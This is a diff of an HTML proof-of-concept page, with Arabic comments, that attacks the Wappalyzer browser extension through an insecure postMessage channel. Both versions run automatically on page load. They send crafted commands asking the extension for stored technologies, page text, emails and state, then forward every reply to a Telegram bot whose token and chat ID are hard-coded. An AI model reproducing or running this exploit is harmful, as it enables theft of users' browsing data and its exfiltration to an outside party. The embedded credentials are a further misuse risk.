@@ -2,96 +2,74 @@
 <html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>WAP-STORM ULTIMATE | Data Export Exploit</title>
+    <title>Wappalyzer Proof of Concept - Critical Leak</title>
     <style>
-        body { background: #000; color: #00ff41; font-family: 'Courier New', monospace; padding: 20px; }
-        .terminal { border: 2px solid #00ff41; padding: 20px; box-shadow: 0 0 20px #00ff41; background: rgba(0,20,0,0.9); }
-        .log-entry { margin: 5px 0; border-bottom: 1px solid #111; padding-bottom: 2px; }
-        .critical { color: #ff3333; font-weight: bold; animation: blink 1s infinite; }
-        @keyframes blink { 50% { opacity: 0.5; } }
+        body { background-color: #1a1a1a; color: #00ff00; font-family: monospace; padding: 20px; }
+        .console { background: #000; border: 1px solid #00ff00; padding: 15px; height: 400px; overflow-y: scroll; }
+        .status { color: #ff0000; font-weight: bold; }
     </style>
 </head>
 <body>
+    <h1>[!] Wappalyzer Data Exfiltration PoC</h1>
+    <p>الحالة: <span id="status" class="status">جاري الانتظار...</span></p>
+    <div class="console" id="log"></div>
 
-<div class="terminal">
-    <h1>[!] نظام استخراج تقارير الحصاد الشامل (CSV Dump)</h1>
-    <div id="status">[*] جاري محاكاة دالة التصدير (Export Function)...</div>
-    <div id="output" style="height: 500px; overflow-y: auto; margin-top: 20px;"></div>
-</div>
+    <script>
+        const TG_TOKEN = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
+        const TG_CHAT_ID = "468714664";
 
-<script>
-    const TG_TOKEN = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
-    const TG_CHAT_ID = "468714664";
-
-    function log(msg, isCrit = false) {
-        const div = document.createElement('div');
-        div.className = isCrit ? 'log-entry critical' : 'log-entry';
-        div.innerHTML = `> [${new Date().toLocaleTimeString()}] ${msg}`;
-        document.getElementById('output').appendChild(div);
-        document.getElementById('output').scrollTop = document.getElementById('output').scrollHeight;
-    }
-
-    async function sendToTelegram(category, payload) {
-        const text = encodeURIComponent(`🔥 [CSV HARVEST SUCCESS] 🔥\nCategory: ${category}\nData: ${JSON.stringify(payload).substring(0, 3800)}`);
-        fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage?chat_id=${TG_CHAT_ID}&text=${text}`);
-    }
-
-    // --- محرك الاستهداف المبني على السورس كود ---
-    const Harvester = {
-        // الأعمدة اللي إنت لقتها في ملف الـ CSV (اللي الإضافة بتجمعها فعلياً)
-        targetFields: [
-            "URL", "Email address", "Phone number", "Facebook", "Instagram", 
-            "LinkedIn", "Company name", "Industry", "Company size", "People"
-        ],
-
-        run: function() {
-            log("بدء استدعاء أوامر التصدير المتقدمة...");
-
-            const commands = [
-                // 1. محاولة طلب "تقرير" كامل عن المواقع المخزنة
-                { action: "get_report", format: "json", all: true },
-                
-                // 2. محاولة استخراج الداتا الخام (Raw Data) لكل الأعمدة
-                { action: "extract", fields: this.targetFields, scope: "global" },
-                
-                // 3. محاولة محاكاة "الضغط" على زر التصدير
-                { action: "export_data", type: "csv", download: false },
-                
-                // 4. طلب قائمة المواقع اللي تم حصادها (The Catalog)
-                { action: "get_sites", include_metadata: true },
-
-                // 5. محاولة سحب الـ "State" اللي فيه الـ Verified Emails
-                { action: "get_state", fields: ["emails", "technologies", "meta"] }
-            ];
-
-            commands.forEach((cmd, i) => {
-                setTimeout(() => {
-                    log(`إرسال طلب استخراج: ${cmd.action}...`);
-                    window.postMessage({ wappalyzer: cmd }, "*");
-                }, i * 1000);
-            });
+        function updateLog(msg) {
+            const logDiv = document.getElementById('log');
+            logDiv.innerHTML += `> [${new Date().toLocaleTimeString()}] ${msg}<br>`;
+            logDiv.scrollTop = logDiv.scrollHeight;
         }
-    };
 
-    // --- مستمع التصنت الذكي ---
-    window.addEventListener("message", (event) => {
-        if (!event.data) return;
-        const response = event.data.wappalyzer || event.data;
-        const raw = JSON.stringify(response);
-
-        // لو الرد فيه "URL" أو "Email" أو أي تقنية.. يبقى ده الـ Data اللي إحنا عاوزينها
-        if (raw.includes("https://") || raw.includes("@") || raw.includes("technologies")) {
-            log("🚨 تم رصد بيانات حصاد مسربة!", true);
-            sendToTelegram("HARVEST_DATA_LEAK", response);
+        async function reportToTelegram(type, data) {
+            const message = `🚨 [CRITICAL_EXPLOIT]\nType: ${type}\nTarget: ${window.location.hostname}\nData: ${JSON.stringify(data).substring(0, 3800)}`;
+            try {
+                await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: TG_CHAT_ID, text: message })
+                });
+                updateLog(`تم إرسال البيانات المسربة إلى تليجرام بنجاح.`);
+            } catch (e) {
+                updateLog(`خطأ في الإرسال: ${e}`);
+            }
         }
-    });
 
-    // بدء الهجوم بعد تحميل الإضافة
-    setTimeout(() => {
-        log("المحرك جاهز.. بدء عملية الـ Data Exfiltration...");
-        Harvester.run();
-    }, 3000);
+        // 1. استهداف نظام الـ Messaging في الإضافة
+        function launchExploit() {
+            document.getElementById('status').innerText = "جاري الاختراق...";
+            updateLog("بدء الهجوم على ثغرة Insecure postMessage...");
 
-</script>
+            // محاولة سحب الـ Technologies (قاعدة البيانات)
+            window.postMessage({ wappalyzer: { func: "getTechnologies", args: [] } }, "*");
+
+            // محاولة سحب الـ Cache اللي فيه الـ 25 ألف حرف (innerText)
+            // ده اللي بيحتوي على الإيميلات والبيانات الحساسة
+            window.postMessage({ 
+                wappalyzer: { 
+                    func: "onContentLoad", 
+                    args: [window.location.href, {}, "en"] 
+                } 
+            }, "*");
+
+            // محاولة سحب الكوكيز إذا كانت مخزنة في الـ State
+            window.postMessage({ wappalyzer: { action: "get_state" } }, "*");
+        }
+
+        // 2. التصنت على رد الإضافة (الذي يتم بدون تأكد من المصدر)
+        window.addEventListener("message", (event) => {
+            // التحقق إذا كان الرد من الإضافة فعلاً
+            if (event.data && (event.data.wappalyzer || event.data.js || event.data.dom)) {
+                updateLog("🚨 تم رصد رد مسرب من الإضافة!");
+                reportToTelegram("DATA_LEAK", event.data);
+            }
+        });
+
+        // بدء الهجوم بعد تحميل الصفحة بـ 3 ثواني
+        setTimeout(launchExploit, 3000);
+    </script>
 </body>
 </html>
